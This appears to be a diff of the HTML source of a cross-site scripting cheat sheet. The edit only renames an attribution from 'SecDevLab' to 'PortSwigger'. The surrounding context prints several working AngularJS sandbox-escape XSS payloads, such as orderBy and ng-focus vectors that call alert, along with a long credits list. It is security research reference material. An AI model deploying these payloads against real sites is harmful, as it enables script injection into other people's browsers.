-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>134</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=dom&csp=0&version=1.4.4&x=toString%28%29.constructor.prototype.charAt%3D%5B%5D.join%3B%20%5B1%2C2%5D%7CorderBy%3AtoString%28%29.constructor.fromCharCode%28120%2C61%2C97%2C108%2C101%2C114%2C116%2C40%2C49%2C41%29"><code>toString().constructor.prototype.charAt=[].join; [1,2]|orderBy:toString().constructor.fromCharCode(120,61,97,108,101,114,116,40,49,41)</code></a>
 																								<div>
@@ -26549,7 +26549,7 @@ $eval(&#039;a(b.c)&#039;);[].push.apply=a;
 												<p>All versions (all browsers) using from</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>91</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=reflected&csp=1&version=1.4.5&x=%3Cinput%20autofocus%20ng-focus%3D%22%24event.composedPath%28%29%7CorderBy%3A%27%5B%5D.constructor.from%28%5B1%5D%2Calert%29%27%22%3E"><code>&lt;input autofocus ng-focus=&quot;$event.composedPath()|orderBy:&#039;[].constructor.from([1],alert)&#039;&quot;&gt;</code></a>
 																								<div>
@@ -26567,7 +26567,7 @@ $eval(&#039;a(b.c)&#039;);[].push.apply=a;
 												<p>All versions (all browsers) shorter using assignment</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>66</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=reflected&csp=1&version=1.4.5&x=%3Cinput%20id%3Dx%20ng-focus%3D%24event.composedPath%28%29%7CorderBy%3A%27%28z%3Dalert%29%281%29%27%3E#x"><code>&lt;input id=x ng-focus=$event.composedPath()|orderBy:&#039;(z=alert)(1)&#039;&gt;</code></a>
 																								<div>
@@ -26585,7 +26585,7 @@ $eval(&#039;a(b.c)&#039;);[].push.apply=a;
 												<p>All versions (all browsers) shorter</p>
 																						
 												<p>
-																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (SecDevLab) 																																						</p>
+																																								<a target="_blank" href="https://twitter.com/garethheyes">Gareth Heyes</a> (PortSwigger) 																																						</p>
 												<p>91</p>
 																								<a target="_blank" href="https://portswigger-labs.net/xss/angularjs.php?type=reflected&csp=1&version=1.4.5&x=%3Cinput%20autofocus%20ng-focus%3D%22%24event.composedPath%28%29%7CorderBy%3A%27%5B%5D.constructor.from%28%5B1%5D%2Calert%29%27%22%3E#x"><code>&lt;input autofocus ng-focus=&quot;$event.composedPath()|orderBy:&#039;[].constructor.from([1],alert)&#039;&quot;&gt;</code></a>
 																								<div>
@@ -30207,7 +30207,7 @@ alert(1)&quot; codebase=javascript:&gt;</code></a>
 
 	<p id="credits" class="h2">Credits</p>
 
-	<p>Brought to you by <a href="https://portswigger.net/research">SecDevLab Research</a>. Created by <a href="https://twitter.com/garethheyes">@garethheyes</a>.</p>
+	<p>Brought to you by <a href="https://portswigger.net/research">PortSwigger Research</a>. Created by <a href="https://twitter.com/garethheyes">@garethheyes</a>.</p>
 
 	<p>This cheat sheet wouldn&#39;t be possible without the web security community who share their research. Big thanks to: 
 		<a href="https://twitter.com/albinowax">James Kettle</a>, <a href="https://twitter.com/cure53berlin">Mario Heiderich</a>, <a href="https://twitter.com/sirdarckcat">Eduardo Vela</a>, <a href="https://twitter.com/kinugawamasato">Masato Kinugawa</a>, <a href="https://twitter.com/filedescriptor">Filedescriptor</a>, LeverOne, <a href="https://twitter.com/BenHayak">Ben Hayak</a>, <a href="https://twitter.com/insertScript">Alex Inführ</a>, <a href="https://twitter.com/avlidienbrunn">Mathias Karlsson</a>, <a href="https://twitter.com/tehjh">Jann Horn</a>, <a href="https://twitter.com/ianhickey1024">Ian Hickey</a>, <a href="https://twitter.com/molnar_g">Gábor Molnár</a>, <a href="https://twitter.com/tsetnep">tsetnep</a>, Psych0tr1a, Skyphire, <a href="https://twitter.com/Qab">Abdulrhman Alqabandi</a>, brainpillow, Kyo, <a href="https://twitter.com/hasegawayosuke">Yosuke Hasegawa</a>, White Jordan, Algol, jackmasa, wpulog, Bolk, <a href="https://twitter.com/RSnake">Robert Hansen</a>, <a href="https://twitter.com/thornmaker">David Lindsay</a>, Superhei, <a href="https://twitter.com/lcamtuf">Michal Zalewski</a>, Renaud Lifchitz, Roman Ivanov, <a href="https://infosec.exchange/@freddy@security.plumbing">Frederik Braun</a>, <a href="https://twitter.com/kkotowicz">Krzysztof Kotowicz</a>, <a href="https://twitter.com/ma1">Giorgio Maone</a>, GreyMagic, <a href="https://twitter.com/mniemietz">Marcus Niemietz</a>, <a href="https://twitter.com/irsdl">Soroush Dalili</a>, <a href="https://twitter.com/WisecWisec">Stefano Di Paola</a>, <a href="https://twitter.com/shafigullin">Roman Shafigullin</a>, <a href="https://twitter.com/LewisArdern">Lewis Ardern</a>, <a href="https://twitter.com/SecurityMB">Michał Bentkowski</a>, <a href="https://twitter.com/dsopas">SØᴘᴀS</a>, <a href="https://twitter.com/avanish46">avanish46</a>, <a href="https://twitter.com/jusbsec">Juuso Käenmäki</a>, <a href="https://twitter.com/jinmo123">jinmo123</a>, <a href="https://twitter.com/itszn13">itszn13</a>, <a href="https://twitter.com/_bayotop">Martin Bajanik</a>, <a href="https://twitter.com/hacker_112">David Granqvist</a>, <a href="https://twitter.com/AndreaTheMiddle">Andrea (theMiddle) Menin</a>, <a href="https://twitter.com/simps0n">simps0n</a>, <a href="https://twitter.com/hahwul">hahwul</a>, <a href="https://twitter.com/phaldrzynski">Paweł Hałdrzyński</a>, <a href="https://twitter.com/shhnjk">Jun Kokatsu</a>, <a href="https://twitter.com/RenwaX23">RenwaX23</a>, <a href="https://twitter.com/sratarun">sratarun</a>, <a href="https://twitter.com/har1sec">har1sec</a>, <a href="https://twitter.com/ycam_asafety">Yann C.</a>, gadhiyasavan, p4fg, diofeher, <a href="https://twitter.com/Black2Fan">Sergey Bobrov</a>, <a href="https://twitter.com/PwnFunction">PwnFunction</a>, <a href="https://twitter.com/k33r0k">Guilherme Keerok</a>, <a href="https://twitter.com/alexbrasetvik">Alex Brasetvik</a>, <a href="https://twitter.com/S1r1u5_">s1r1us</a>, ngyikp, the-xentropy, <a href="https://twitter.com/Rando02355205">Rando111111</a>, <a href="https://stackoverflow.com/users/8376184/fzs">Fzs</a>, <a href="https://twitter.com/ladecruze">Sivakumar</a>, <a href="https://github.com/dwisiswant0">Dwi Siswanto</a>, <a href="https://twitter.com/bxmbn">bxmbn</a>, <a href="https://github.com/tarunkant">Tarunkant Gupta</a>, <a href="https://twitter.com/laytonctf">laytonctf</a>, Begeek, Hannes Leopold, yawnmoth, Yair Amit, Franz Sedlmaier, Łukasz Pilorz, Steven Christey, Dan Crowley, Rene Ledosquet, Kurt Huwig, Moritz Naumann, Jonathan Vanasco, nEUrOO, Sec Consult, Timo, Ozh, <a href="https://twitter.com/randomdross">David Ross</a>, Lukasz Plonka (sp3x), xhzeem, <a href="https://twitter.com/h4nsmach1ne">Mach1ne</a>, <a href="https://x.com/amirmsafari">AmirMohammad Safari</a>, <a href="https://github.com/evilpie">Tom Schuster</a>, <a href="https://github.com/wcraft-log">Wcraft-log</a>, <a href="https://github.com/filipnyquist">Filipnyquist</a>, <a href="https://twitter.com/zhenwarx">zhenwarx</a>, <a href="https://twitter.com/smhtahsin33">smhtahsin33</a>, <a href="https://twitter.com/DevSec0ps">Andrei Nicolaiciuc</a>, <a href="https://github.com/Hiv01tag3">Hiv01tag3</a>, <a href="https://github.com/Hipapheralkus">Andrej Šimko</a>, <a href="https://twitter.com/parrot409">parrot409</a>, <a href="https://x.com/terjanq">terjanq</a>, <a href="https://x.com/_0x999">_0x999</a>, <a href="https://x.com/isacaya_">isacaya_</a>, <a href="https://twitter.com/williamserizao">williamserizao</a>, <a href="https://github.com/2nasandw1ch">Mikhail Khramenkov</a>, <a href="https://x.com/evisneffos">soffensive</a>, <a href="https://github.com/hunter0x8">Muhammad Ahsan</a>, <a href="https://github.com/alessandrorumampuk">Alessandro Rumampuk</a>, <a href="https://github.com/Geetub">Geetub</a>, <a href="https://github.com/skarn958">Skarn958</a>	</p>
